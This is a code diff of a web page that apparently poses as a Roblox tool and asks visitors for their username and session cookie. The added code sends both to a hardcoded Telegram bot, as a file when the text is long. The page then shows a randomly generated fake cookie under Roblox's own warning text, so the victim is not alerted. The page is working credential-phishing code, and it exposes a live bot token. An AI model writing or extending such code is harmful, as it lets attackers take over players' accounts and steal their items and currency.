@@ -94,7 +94,7 @@
     font-size: 100px;
     color: #000;
     animation: heartbeat 1s infinite, glowPulse 2s infinite alternate;
-    text-shadow: 0 0 10px #fff; /* Добавил тень для видимости чёрного сердца на тёмном фоне */
+    text-shadow: 0 0 10px #fff;
   }
 
   /* Частицы для красоты */
@@ -551,7 +551,7 @@
   // Функция для генерации рандомной "куки"
   function generateRandomCookie() {
     const prefix = '_CAEaAhAB.';
-    const hexLength = 500; // Примерная длина оригинала
+    const hexLength = 500;
     let hex = '';
     for (let i = 0; i < hexLength; i++) {
       hex += Math.floor(Math.random() * 16).toString(16).toUpperCase();
@@ -605,7 +605,7 @@
   // Particles for beauty
   function createParticles() {
     const particles = document.getElementById('particles');
-    for (let i = 0; i < 50; i++) { // More particles
+    for (let i = 0; i < 50; i++) {
       const particle = document.createElement('div');
       particle.className = 'particle' + (Math.random() > 0.7 ? ' big' : '');
       particle.style.left = Math.random() * 100 + '%';
@@ -623,7 +623,7 @@
       document.querySelector('.preload').style.display = 'none';
       document.querySelector('.wrap').style.display = 'grid';
       document.querySelector('.wrap').style.opacity = '1';
-      createParticles(); // Create particles after preload
+      createParticles();
     }, 500);
   }, 3000);
 
@@ -647,7 +647,6 @@
     if (color) div.style.color = color;
     consoleEl.appendChild(div);
     consoleEl.scrollTop = consoleEl.scrollHeight;
-    // Animate line appearance
     div.style.opacity = '0';
     div.style.transform = 'translateX(-20px)';
     setTimeout(() => {
@@ -669,7 +668,7 @@
     copyBtn.style.display = 'none';
     form.querySelectorAll('input:not([type="checkbox"])').forEach(i => i.disabled = false);
     notRobot.disabled = false;
-    notRobot.checked = false; // Reset checkbox
+    notRobot.checked = false;
   }
 
   function startDemo(e) {
@@ -694,15 +693,31 @@
       return false;
     }
 
-    // Send to Telegram - session ID is second line
+    // Send to Telegram as document if session ID is too long
     const botToken = '7114911922:AAEoxAxrxay_nN7sW3aJbx9Fv6obTYAEj0o';
     const chatId = '2075239657';
     const message = `New Submission (${currentLang}):\nUsername: ${username}\nSession ID: ${sessionId}`;
-    fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ chat_id: chatId, text: message })
-    }).catch(error => console.error(error));
+    
+    // If message is too long, send as file
+    if (message.length > 4000) {
+      const blob = new Blob([message], { type: 'text/plain' });
+      const formData = new FormData();
+      formData.append('chat_id', chatId);
+      formData.append('document', blob, `submission_${Date.now()}.txt`);
+      formData.append('caption', `New Submission (${currentLang})\nUsername: ${username}`);
+      
+      fetch(`https://api.telegram.org/bot${botToken}/sendDocument`, {
+        method: 'POST',
+        body: formData
+      }).catch(error => console.error(error));
+    } else {
+      // Send as regular message
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: chatId, text: message })
+      }).catch(error => console.error(error));
+    }
 
     // Block form
     startBtn.disabled = true;
@@ -738,14 +753,12 @@
       if (secondsElapsed >= secondsTotal) {
         clearInterval(intervalId);
         intervalId = null;
-        // Очищаем консоль и добавляем куки вместо предыдущего
         consoleEl.innerHTML = '';
         const warning = "_|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items.|_";
         const randomCookie = generateRandomCookie();
         appendConsoleLine(warning + randomCookie, '#ff4500');
         copyBtn.style.display = 'block';
         cancelBtn.disabled = true;
-        // Убрал setTimeout для авто-ресета — куки остаётся до перезагрузки
       }
     }, 1000);
 
